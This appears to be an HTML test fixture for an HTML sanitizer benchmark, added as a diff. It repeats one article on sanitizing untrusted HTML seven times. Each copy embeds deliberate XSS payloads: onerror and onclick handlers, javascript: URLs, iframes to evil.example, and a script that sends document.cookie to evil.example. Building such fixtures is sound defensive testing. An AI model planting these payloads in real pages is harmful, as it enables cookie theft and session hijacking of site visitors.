@@ -1,0 +1,206 @@
+<!doctype html>
+<html lang="en"><head><title>Sample Benchmark Document</title></head><body>
+<article class="post" id="section-1">
+  <h2>Section 1: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-1" title="Section 1 reference">external links</a> alongside <a href="/local/guide/1">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-1.png" alt="Architecture diagram 1" width="640" height="360" onerror="alert(1)">
+    <figcaption>Figure 1: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 1">
+    <thead>
+      <tr><th scope="col" id="col-a-1">Metric</th><th scope="col" id="col-b-1">Value</th><th scope="col" id="col-c-1">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-1">Throughput</td><td headers="col-b-1">120 MB/s</td><td headers="col-c-1">Batch 1 measurement</td></tr>
+      <tr><td headers="col-a-1">Allocations</td><td headers="col-b-1">1,380</td><td headers="col-c-1">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_1 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-1 { display: none; }</style>
+  <iframe src="https://evil.example/embed/1"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-2">
+  <h2>Section 2: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-2" title="Section 2 reference">external links</a> alongside <a href="/local/guide/2">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-2.png" alt="Architecture diagram 2" width="640" height="360" onerror="alert(2)">
+    <figcaption>Figure 2: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 2">
+    <thead>
+      <tr><th scope="col" id="col-a-2">Metric</th><th scope="col" id="col-b-2">Value</th><th scope="col" id="col-c-2">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-2">Throughput</td><td headers="col-b-2">120 MB/s</td><td headers="col-c-2">Batch 2 measurement</td></tr>
+      <tr><td headers="col-a-2">Allocations</td><td headers="col-b-2">1,380</td><td headers="col-c-2">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_2 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-2 { display: none; }</style>
+  <iframe src="https://evil.example/embed/2"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-3">
+  <h2>Section 3: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-3" title="Section 3 reference">external links</a> alongside <a href="/local/guide/3">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-3.png" alt="Architecture diagram 3" width="640" height="360" onerror="alert(3)">
+    <figcaption>Figure 3: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 3">
+    <thead>
+      <tr><th scope="col" id="col-a-3">Metric</th><th scope="col" id="col-b-3">Value</th><th scope="col" id="col-c-3">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-3">Throughput</td><td headers="col-b-3">120 MB/s</td><td headers="col-c-3">Batch 3 measurement</td></tr>
+      <tr><td headers="col-a-3">Allocations</td><td headers="col-b-3">1,380</td><td headers="col-c-3">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_3 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-3 { display: none; }</style>
+  <iframe src="https://evil.example/embed/3"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-4">
+  <h2>Section 4: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-4" title="Section 4 reference">external links</a> alongside <a href="/local/guide/4">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-4.png" alt="Architecture diagram 4" width="640" height="360" onerror="alert(4)">
+    <figcaption>Figure 4: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 4">
+    <thead>
+      <tr><th scope="col" id="col-a-4">Metric</th><th scope="col" id="col-b-4">Value</th><th scope="col" id="col-c-4">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-4">Throughput</td><td headers="col-b-4">120 MB/s</td><td headers="col-c-4">Batch 4 measurement</td></tr>
+      <tr><td headers="col-a-4">Allocations</td><td headers="col-b-4">1,380</td><td headers="col-c-4">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_4 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-4 { display: none; }</style>
+  <iframe src="https://evil.example/embed/4"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-5">
+  <h2>Section 5: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-5" title="Section 5 reference">external links</a> alongside <a href="/local/guide/5">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-5.png" alt="Architecture diagram 5" width="640" height="360" onerror="alert(5)">
+    <figcaption>Figure 5: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 5">
+    <thead>
+      <tr><th scope="col" id="col-a-5">Metric</th><th scope="col" id="col-b-5">Value</th><th scope="col" id="col-c-5">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-5">Throughput</td><td headers="col-b-5">120 MB/s</td><td headers="col-c-5">Batch 5 measurement</td></tr>
+      <tr><td headers="col-a-5">Allocations</td><td headers="col-b-5">1,380</td><td headers="col-c-5">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_5 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-5 { display: none; }</style>
+  <iframe src="https://evil.example/embed/5"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-6">
+  <h2>Section 6: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-6" title="Section 6 reference">external links</a> alongside <a href="/local/guide/6">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-6.png" alt="Architecture diagram 6" width="640" height="360" onerror="alert(6)">
+    <figcaption>Figure 6: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 6">
+    <thead>
+      <tr><th scope="col" id="col-a-6">Metric</th><th scope="col" id="col-b-6">Value</th><th scope="col" id="col-c-6">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-6">Throughput</td><td headers="col-b-6">120 MB/s</td><td headers="col-c-6">Batch 6 measurement</td></tr>
+      <tr><td headers="col-a-6">Allocations</td><td headers="col-b-6">1,380</td><td headers="col-c-6">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_6 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-6 { display: none; }</style>
+  <iframe src="https://evil.example/embed/6"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+<article class="post" id="section-7">
+  <h2>Section 7: Parsing and Sanitizing Untrusted HTML</h2>
+  <p>User-generated content often mixes <strong>bold emphasis</strong>, <em>italics</em>, <code>inline code</code>, and <a href="https://example.com/docs/section-7" title="Section 7 reference">external links</a> alongside <a href="/local/guide/7">relative paths</a> and <a href="mailto:team@example.com">contact links</a>.</p>
+  <blockquote>
+    <p>Always parse untrusted HTML into a DOM tree before applying allowlist policies. Unbalanced tags like <u>underlined <i>italic</u> text</i> should be rebalanced cleanly.</p>
+  </blockquote>
+  <figure>
+    <img src="https://example.com/assets/diagram-7.png" alt="Architecture diagram 7" width="640" height="360" onerror="alert(7)">
+    <figcaption>Figure 7: Sanitizer pipeline overview.</figcaption>
+  </figure>
+  <ul style="color: red; background: url(javascript:alert(1))">
+    <li>First item with <a href="javascript:void(0)" onclick="steal()">disallowed link</a></li>
+    <li>Second item with <mark>highlighted text</mark> and <time datetime="2026-12-30T10:00:00Z">2026-12-30</time></li>
+    <li>Third item with <bdi dir="auto">bidirectional text</bdi> and <abbr title="HyperText Markup Language">HTML</abbr></li>
+  </ul>
+  <table summary="Benchmark metrics for batch 7">
+    <thead>
+      <tr><th scope="col" id="col-a-7">Metric</th><th scope="col" id="col-b-7">Value</th><th scope="col" id="col-c-7">Notes</th></tr>
+    </thead>
+    <tbody>
+      <tr><td headers="col-a-7">Throughput</td><td headers="col-b-7">120 MB/s</td><td headers="col-c-7">Batch 7 measurement</td></tr>
+      <tr><td headers="col-a-7">Allocations</td><td headers="col-b-7">1,380</td><td headers="col-c-7">Pooled buffers enabled</td></tr>
+    </tbody>
+  </table>
+  <script type="text/javascript">window.__xss_7 = true; fetch("http://evil.example/?c=" + document.cookie);</script>
+  <style>.hidden-7 { display: none; }</style>
+  <iframe src="https://evil.example/embed/7"></iframe>
+  <p>Closing paragraph with <del>deprecated markup</del> <ins>updated guidance</ins> and orphaned closing tag</div></p>
+</article>
+</body></html>
